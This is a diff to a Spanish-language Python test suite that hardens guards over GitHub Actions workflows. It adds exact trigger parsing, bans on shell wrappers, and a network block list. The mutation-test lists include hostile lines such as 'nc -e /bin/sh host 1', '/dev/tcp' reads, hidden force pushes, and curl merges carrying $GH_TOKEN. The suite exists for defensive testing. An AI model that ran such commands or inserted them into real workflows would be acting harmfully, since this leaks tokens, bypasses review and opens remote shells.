@@ -27,6 +27,11 @@ ESPERADOS = {
     "render.yml": ({"push"}, True, False),
     "pruebas.yml": ({"push", "pull_request"}, False, False),
 }
+TRIGGERS = {
+    "mensual.yml": {"push": {"branches": ["main"], "paths": [CSV, BOLETINES]}},
+    "render.yml": {"push": {"branches": ["datos/**"]}},
+    "pruebas.yml": {"push": {"branches": ["**"]}, "pull_request": {}},
+}
 ACCIONES_PERMITIDAS = {"actions/checkout", "actions/setup-python", "actions/setup-node"}
 # Un `git push` solo puede ser `git push origin <RAMA|HEAD:refs/heads/RAMA>`.
 PUSH_OK = re.compile(r"^(HEAD:refs/heads/)?\$RAMA$")
@@ -76,30 +81,53 @@ def bloques_run(t: str) -> list[str]:
     return [re.sub(r"\\\n", " ", b) for b in salida]
 
 
+def sustituciones(linea: str) -> list[str]:
+    """Texto interior de cada `$( ... )` de la línea (también dentro de comillas dobles y
+    anidadas), para que un `git push` escondido ahí lo vean las guardas."""
+    salida = []
+    for m in re.finditer(r"\$\(", linea):
+        prof, i, simple = 1, m.end(), False
+        while i < len(linea) and prof:
+            c = linea[i]
+            if c == "'":
+                simple = not simple
+            elif not simple and c == "(":
+                prof += 1
+            elif not simple and c == ")":
+                prof -= 1
+            i += 1
+        interior = linea[m.end():i - 1 if prof == 0 else i]
+        salida.append(interior)
+    return salida
+
+
 def segmentos(t: str) -> list[list[str]]:
     """Cada comando de shell de los `run:`, ya tokenizado y sin comillas (`;`, `&&`, `|`, `(`...
-    separan comandos). Un comando que no se puede tokenizar se devuelve como ['<ilegible>', ...]."""
+    separan comandos), incluidos los de las sustituciones `$( ... )`. Un comando que no se puede
+    tokenizar se devuelve como ['<ilegible>', ...]."""
     salida = []
-    for bloque in bloques_run(t):
-        for linea in bloque.splitlines():
-            try:
-                lex = shlex.shlex(linea, posix=True, punctuation_chars=True)
-                lex.whitespace_split = True
-                lex.commenters = ""
-                tokens = list(lex)
-            except ValueError:
-                salida.append(["<ilegible>", linea])
-                continue
-            actual: list[str] = []
-            for tk in tokens:
-                if tk and set(tk) <= set(";&|()<>"):
-                    if actual:
-                        salida.append(actual)
-                    actual = []
-                else:
-                    actual.append(tk)
-            if actual:
-                salida.append(actual)
+    lineas = [ln for bloque in bloques_run(t) for ln in bloque.splitlines()]
+    while lineas:
+        linea = lineas.pop(0)
+        lineas += sustituciones(linea)
+        try:
+            lex = shlex.shlex(linea, posix=True, punctuation_chars=True)
+            lex.whitespace_split = True
+            lex.commenters = ""
+            tokens = list(lex)
+        except ValueError:
+            salida.append(["<ilegible>", linea])
+            continue
+        actual: list[str] = []
+        for tk in tokens:
+            if tk and set(tk) <= set(";&|()<>"):
+                if actual:
+                    salida.append(actual)
+                actual = []
+            else:
+                actual.append(tk)
+        if actual:
+            salida.append(actual)
     return salida
 
 
@@ -212,27 +240,57 @@ def guarda_contexto(nombre: str, t: str) -> list[str]:
     return malas
 
 
-def eventos(t: str) -> set[str]:
+def _escalar(s: str) -> str:
+    s = s.strip()
+    return s[1:-1] if len(s) >= 2 and s[0] == s[-1] and s[0] in "'\"" else s
+
+
+def parse_on(t: str) -> dict:
+    """Bloque `on:` como {evento: {clave: [valores] | 'escalar'}}. Parser de texto mínimo (sin
+    YAML): lo que no entiende queda como entrada `<desconocido>` para que la comparación exacta
+    falle en vez de pasar por alto una forma rara."""
     limpio = sin_comentarios(t)
     m = re.search(r"^[\"']?on[\"']?:[ \t]*(.*)$", limpio, flags=re.M)
     if not m:
-        return set()
-    if m.group(1).strip():
-        return set(re.findall(r"[a-z_]+", m.group(1)))
-    claves = set()
-    for linea in limpio[m.end():].splitlines()[1:]:
-        if linea.strip() and not linea.startswith(" "):
+        return {"<sin on>": {}}
+    resto = m.group(1).strip()
+    if resto:
+        return {e: {} for e in re.findall(r"[A-Za-z_][\w-]*", resto)}
+    salida: dict = {}
+    evento = clave = None
+    for linea in limpio[m.end():].splitlines():
+        if not linea.strip():
+            continue
+        if not linea.startswith(" "):
             break
-        k = re.match(r"^  ([a-z_]+):", linea)
-        if k:
-            claves.add(k.group(1))
-    return claves
+        sangria, texto = len(linea) - len(linea.lstrip()), linea.strip()
+        if sangria == 2 and (k := re.fullmatch(r"([\w-]+):", texto)):
+            evento, clave = k.group(1), None
+            salida[evento] = {}
+        elif sangria == 4 and evento and (k := re.fullmatch(r"([\w-]+):\s*(.*)", texto)):
+            clave, valor = k.group(1), k.group(2)
+            if valor.startswith("["):
+                salida[evento][clave] = [_escalar(v) for v in valor.strip("[]").split(",")
+                                         if v.strip()]
+            else:
+                salida[evento][clave] = _escalar(valor) if valor else []
+        elif sangria == 6 and evento and clave and texto.startswith("- ") and isinstance(
+                salida[evento].get(clave), list):
+            salida[evento][clave].append(_escalar(texto[2:]))
+        else:
+            salida.setdefault("<desconocido>", {}).setdefault("lineas", []).append(texto)
+    return salida
+
+
+def eventos(t: str) -> set[str]:
+    return set(parse_on(t))
 
 
 def guarda_disparadores(nombre: str, t: str) -> list[str]:
-    esperados = ESPERADOS[nombre][0]
-    if eventos(t) != esperados:
-        return [f"eventos {sorted(eventos(t))} != {sorted(esperados)}"]
+    """Igualdad exacta del bloque `on:`: una rama, un path o un evento de más es una violación
+    (p. ej. `- '**'` o `- main` junto a `datos/**` haría que render empujara a main)."""
+    if parse_on(t) != TRIGGERS[nombre]:
+        return [f"on: {parse_on(t)} != {TRIGGERS[nombre]}"]
     return []
 
 
@@ -333,9 +391,64 @@ def guarda_cli(nombre: str, t: str) -> list[str]:
     return malas
 
 
+SHELLS = {"bash", "sh", "zsh", "dash", "ksh", "ash", "fish", "csh", "tcsh", "busybox"}
+ENVOLTORIOS = {"eval", "exec", "xargs", "source", "nohup", "setsid"}
+INTERPRETES = {"perl", "ruby", "php", "lua", "tclsh", "pwsh", "powershell", "osascript"}
+PY_PROHIBIDO = ("git", "gh", "curl", "urllib", "http", "subprocess", "os.system", "merge",
+                "socket", "eval", "exec", "__import__", "pty", "ftplib", "smtplib")
+
+
+def guarda_envoltorios(nombre: str, t: str) -> list[str]:
+    """Sin shells anidados ni envoltorios que oculten un `git push` o un `gh` a las demás guardas
+    (`bash -c '...'`, `eval`, `xargs`, `source`, `. x`, `nohup`, backticks), y los intérpretes
+    solo con las formas conocidas: `python3 -m acera.cli|pytest`, un `python3 -c` sin nada de
+    red, git ni fusión, y `node --test`."""
+    malas = []
+    for b in bloques_run(t):
+        for linea in b.splitlines():
+            if "`" in linea:
+                malas.append(f"backticks: {linea}")
+            if re.search(r"(^|[\s;&|(])(?:\S*/)?(?:%s)\s+(?:-\S*c\S*|--command)\b"
+                         % "|".join(SHELLS), linea):
+                malas.append(f"shell -c: {linea}")
+            if re.search(r"\$\{?SHELL\b", linea):
+                malas.append(f"$SHELL: {linea}")
+    for seg in segmentos(t):
+        base = [a.rsplit("/", 1)[-1] for a in seg]
+        if seg[0] == ".":
+            malas.append(f"dot-source: {seg}")
+        for a in base:
+            if a in SHELLS or a in ENVOLTORIOS or a in INTERPRETES:
+                malas.append(f"shell, envoltorio o intérprete no permitido ({a}): {seg}")
+        for i, a in enumerate(base):
+            if re.fullmatch(r"python[\d.]*", a):
+                sig = seg[i + 1:i + 3]
+                if sig[:1] == ["-m"] and sig[1:2] in (["acera.cli"], ["pytest"]):
+                    continue
+                if sig[:1] == ["-c"] and len(sig) == 2:
+                    if any(p in sig[1].lower() for p in PY_PROHIBIDO):
+                        malas.append(f"python -c con texto prohibido: {seg}")
+                    continue
+                malas.append(f"python con forma no permitida: {seg}")
+            if a == "node" and seg[i + 1:i + 2] != ["--test"]:
+                malas.append(f"node solo con --test: {seg}")
+    return malas
+
+
+RED = (r"\b(curl|wget|nc|ncat|netcat|socat|telnet|ssh|scp|ftp)\b", r"api\.github\.com",
+       r"https?://", r"/dev/tcp", r"/merges?\b", r"\bmerges\b",
+       r"\$\{?(GH_TOKEN|GITHUB_TOKEN)\b")
+
+
+def guarda_red(nombre: str, t: str) -> list[str]:
+    """Los `run:` no hacen peticiones HTTP propias (solo `gh` con subcomandos permitidos) ni leen
+    el token: ninguna ruta a la API de fusión (`/pulls/N/merge`, `/merges`) y nada de curl/wget."""
+    return [f"{p}: {b}" for b in bloques_run(t) for p in RED if re.search(p, b, flags=re.I)]
+
+
 GUARDAS = [guarda_push, guarda_git, guarda_gh, guarda_expresiones_en_run, guarda_contexto,
            guarda_disparadores, guarda_acciones, guarda_permisos, guarda_credenciales,
-           guarda_concurrencia, guarda_cli]
+           guarda_concurrencia, guarda_cli, guarda_envoltorios, guarda_red]
 
 
 # --- los archivos reales ------------------------------------------------------------------------
@@ -352,16 +465,9 @@ def test_guardas_sobre_los_archivos_reales(nombre, guarda):
 
 
 def test_disparadores_de_cada_archivo():
-    todos = leer_todos()
-    m = sin_comentarios(todos["mensual.yml"])
-    on = m.split("\npermissions:")[0]
-    assert re.search(r"branches:\n\s+- main\n", on)
-    assert re.search(r"paths:\n\s+- '" + re.escape(CSV) + r"'\n\s+- '" + re.escape(BOLETINES)
-                     + r"'\n", on)
-    r = sin_comentarios(todos["render.yml"]).split("\npermissions:")[0]
-    assert re.search(r"branches:\n\s+- 'datos/\*\*'\n", r)
-    p = sin_comentarios(todos["pruebas.yml"]).split("\npermissions:")[0]
-    assert "push:" in p and "pull_request:" in p
+    for nombre, texto in leer_todos().items():
+        assert parse_on(texto) == TRIGGERS[nombre], nombre
+    assert set(TRIGGERS) == set(ESPERADOS)
 
 
 def test_solo_pruebas_corre_en_pull_request():
@@ -667,3 +773,180 @@ def test_los_guardas_aceptan_el_texto_real_tras_inyectar_algo_inocuo():
     t = inyectar(leer_todos()["mensual.yml"], 'echo "$RAMA"', "git status --short")
     for guarda in (guarda_push, guarda_git, guarda_gh, guarda_expresiones_en_run, guarda_cli):
         assert guarda("mensual.yml", t) == [], guarda.__name__
+
+
+# --- ronda 2: disparadores exactos, envoltorios de shell y fusión por REST ---------------------
+
+
+def test_el_parser_de_on_entiende_los_archivos_reales():
+    assert parse_on(leer_todos()["mensual.yml"]) == {
+        "push": {"branches": ["main"], "paths": [CSV, BOLETINES]}}
+    assert parse_on("on: push\n") == {"push": {}}
+    assert parse_on("on: [push, pull_request]\n") == {"push": {}, "pull_request": {}}
+    assert parse_on("name: x\n") != {}
+
+
+def _con_on(nombre: str, antes: str, despues: str) -> str:
+    return mutar(nombre, antes, despues)
+
+
+MUTACIONES_ON = [
+    # (archivo, texto a reemplazar, reemplazo)
+    ("render.yml", "      - 'datos/**'\n", "      - 'datos/**'\n      - '**'\n"),
+    ("render.yml", "      - 'datos/**'\n", "      - 'datos/**'\n      - main\n"),
+    ("render.yml", "      - 'datos/**'\n", "      - 'datos/**'\n      - '*'\n"),
+    ("render.yml", "      - 'datos/**'\n", "      - 'datos/**'\n      - \"main\"\n"),
+    ("render.yml", "      - 'datos/**'\n", "      - '**'\n"),
+    ("render.yml", "    branches:\n      - 'datos/**'\n",
+     "    branches:\n      - 'datos/**'\n    paths:\n      - 'entrada/**'\n"),
+    ("render.yml", "    branches:\n", "    tags:\n      - '*'\n    branches:\n"),
+    ("render.yml", "    branches:\n", "    branches-ignore:\n      - 'x'\n    branches:\n"),
+    ("render.yml", "    branches:\n      - 'datos/**'\n",
+     "    branches: [main, 'datos/**']\n"),
+    ("render.yml", "    branches:\n      - 'datos/**'\n", "    branches: ['**']\n"),
+    ("render.yml", "  push:\n", "  pull_request:\n  push:\n"),
+    ("render.yml", "\non:\n", "\non: [push, pull_request]\n"),
+    ("mensual.yml", "      - main\n", "      - main\n      - '**'\n"),
+    ("mensual.yml", "      - main\n", "      - main\n      - 'datos/**'\n"),
+    ("mensual.yml", "      - main\n", "      - '**'\n"),
+    ("mensual.yml", "      - main\n", ""),
+    ("mensual.yml", "      - 'entrada/boletines/**'\n", ""),
+    ("mensual.yml", "      - 'entrada/boletines/**'\n",
+     "      - 'entrada/boletines/**'\n      - 'datos/**'\n"),
+    ("mensual.yml", "      - 'entrada/Mapa de Proyectos ACERA.csv'\n", ""),
+    ("mensual.yml", "      - 'entrada/boletines/**'\n", "      - '**'\n"),
+    ("mensual.yml", "    paths:\n", "    tags:\n      - 'v*'\n    paths:\n"),
+    ("mensual.yml", "    paths:\n", "    paths-ignore:\n      - 'x'\n    paths:\n"),
+    ("mensual.yml", "  push:\n", "  push:\n    branches-ignore:\n      - 'x'\n"),
+    ("pruebas.yml", "      - '**'\n", "      - '**'\n      - main\n"),
+    ("pruebas.yml", "      - '**'\n", "      - main\n"),
+    ("pruebas.yml", "      - '**'\n", ""),
+    ("pruebas.yml", "  pull_request:\n", "  pull_request:\n    branches:\n      - main\n"),
+    ("pruebas.yml", "  pull_request:\n", "  pull_request_target:\n"),
+    ("pruebas.yml", "  pull_request:\n", ""),
+    ("pruebas.yml", "  pull_request:\n", "  pull_request:\n  workflow_run:\n"),
+    ("pruebas.yml", "  pull_request:\n", "  pull_request:\n  schedule:\n    - cron: '0 0 * * *'\n"),
+]
+
+
+@pytest.mark.parametrize("nombre,antes,despues", MUTACIONES_ON)
+def test_mutacion_de_disparadores_exactos_rechazada(nombre, antes, despues):
+    assert guarda_disparadores(nombre, mutar(nombre, antes, despues))
+
+
+ENVOLTORIOS_MALOS = [
+    "bash -c 'git push -f origin \"$RAMA\"'",
+    "sh -c \"git push origin HEAD:main\"",
+    "eval \"git push -f origin $RAMA\"",
+    "bash -c \"gh pr merge 1\"",
+    "sh -c 'gh pr merge --squash 1'",
+    "zsh -c 'git push -f origin x'",
+    "dash -c \"git push -f origin x\"",
+    "bash -lc 'git push -f origin x'",
+    "/bin/bash -c 'git push -f origin x'",
+    "/usr/bin/env bash -c 'git push -f origin x'",
+    "env sh -c 'gh pr merge 1'",
+    "$SHELL -c 'git push -f origin x'",
+    "nohup git push -f origin \"$RAMA\"",
+    "setsid git push -f origin \"$RAMA\"",
+    "exec git push -f origin \"$RAMA\"",
+    "echo x | xargs git push -f origin",
+    "echo 1 | xargs gh pr merge",
+    "source ./x.sh",
+    ". ./x.sh",
+    "true && . ./x.sh",
+    "bash ./x.sh",
+    "sh x.sh",
+    "`git push -f origin x`",
+    "X=\"$(bash -c 'git push -f origin x')\"",
+    "python3 -c 'import subprocess; subprocess.run([\"git\", \"push\", \"-f\"])'",
+    "python3 -c 'import urllib.request as u; u.urlopen(\"x\")'",
+    "python3 -c \"import os; os.system('x')\"",
+    "python3 -c 'print(\"merge\")'",
+    "python3 -c 'import socket'",
+    "python3 script.py",
+    "python3 - <<'EOF'",
+    "python3 -",
+    "perl -e 'system(\"git push -f\")'",
+    "ruby -e 'x'",
+    "node -e 'x'",
+    "node script.js",
+]
+
+
+@pytest.mark.parametrize("linea", ENVOLTORIOS_MALOS)
+def test_mutacion_envoltorio_rechazado(linea):
+    t = inyectar(leer_todos()["mensual.yml"], linea)
+    assert guarda_envoltorios("mensual.yml", t)
+
+
+# Los envoltorios de la finding 2 que ocultan un push o un merge también deben ser rechazados
+# por el conjunto de guardas (las guardas de push/gh no ven dentro de `bash -c '...'`, pero la de
+# envoltorios sí) y las sustituciones `$( )` las ven directamente las guardas de push y gh.
+@pytest.mark.parametrize("linea", [
+    "bash -c 'git push -f origin \"$RAMA\"'", 'sh -c "git push origin HEAD:main"',
+    'eval "git push -f origin $RAMA"', 'bash -c "gh pr merge 1"', "sh -c 'gh pr merge --squash 1'",
+    "zsh -c 'git push -f origin x'", 'dash -c "git push -f origin x"',
+    'nohup git push -f origin "$RAMA"', "echo 1 | xargs gh pr merge",
+    "`git push -f origin x`", "X=\"$(bash -c 'git push -f origin x')\"",
+])
+def test_mutacion_envoltorio_rechazado_por_el_conjunto(linea):
+    t = inyectar(leer_todos()["mensual.yml"], linea)
+    assert guarda_envoltorios("mensual.yml", t)
+
+
+@pytest.mark.parametrize("linea,guarda", [
+    ('echo "$(git push -f origin x)"', guarda_push),
+    ('X="$(echo "$(git push -f origin x)")"', guarda_push),
+    ('X="$(gh pr merge 1)"', guarda_gh),
+    ('X="$(gh pr merge 1)"', guarda_gh),
+    ('echo "${Y:-$(git push origin main)}"', guarda_push),
+    ('X="$(curl -s example.org)"', guarda_red),
+])
+def test_mutacion_sustitucion_rechazada(linea, guarda):
+    assert guarda("mensual.yml", inyectar(leer_todos()["mensual.yml"], linea))
+
+
+def test_python_c_legitimo_se_sigue_aceptando_y_se_ve():
+    t = leer_todos()["mensual.yml"]
+    vistos = [s for s in segmentos(t) if "python3" in s and "-c" in s]
+    assert vistos, "la guarda debe ver el python3 -c dentro de $( )"
+    assert "pendientes.json" in vistos[0][vistos[0].index("-c") + 1]
+    assert guarda_envoltorios("mensual.yml", t) == []
+
+
+RED_MALAS = [
+    'curl -X PUT -H "Authorization: Bearer $GH_TOKEN" https://x/pulls/$PR/merge',
+    'curl -X PUT -H "Authorization: Bearer $GH_TOKEN" "$API/repos/o/r/pulls/$PR/merge"',
+    "curl -s example.org",
+    "wget -qO- example.org",
+    "echo https://api.github.com/repos/o/r/pulls/1/merge",
+    "echo api.github.com/repos/o/r",
+    "gh api repos/o/r/merges",
+    "gh api -X PUT repos/o/r/pulls/1/merge",
+    "echo repos/o/r/merges",
+    "echo pulls/1/merge",
+    "nc -e /bin/sh host 1",
+    "ncat host 1",
+    "socat - TCP:host:1",
+    'echo "$GH_TOKEN"',
+    'echo "${GITHUB_TOKEN}"',
+    "cat < /dev/tcp/host/80",
+    "ssh host",
+]
+
+
+@pytest.mark.parametrize("linea", RED_MALAS)
+def test_mutacion_red_o_fusion_por_rest_rechazada(linea):
+    t = inyectar(leer_todos()["mensual.yml"], linea)
+    assert any(g("mensual.yml", t) for g in (guarda_red, guarda_gh)), linea
+    if "gh api" not in linea:
+        assert guarda_red("mensual.yml", t), linea
+
+
+def test_curl_de_la_finding_en_el_paso_del_pr_es_rechazado():
+    t = mutar("mensual.yml", '          gh pr comment "$PR" --edit-last --create-if-none --body "$N pendientes por investigar"\n',
+              '          gh pr comment "$PR" --edit-last --create-if-none --body "$N pendientes por investigar"\n'
+              '          curl -X PUT -H "Authorization: Bearer $GH_TOKEN" https://api.github.com/repos/$GH_REPO/pulls/$PR/merge\n')
+    assert guarda_red("mensual.yml", t)
+    assert any(g("mensual.yml", t) for g in GUARDAS)
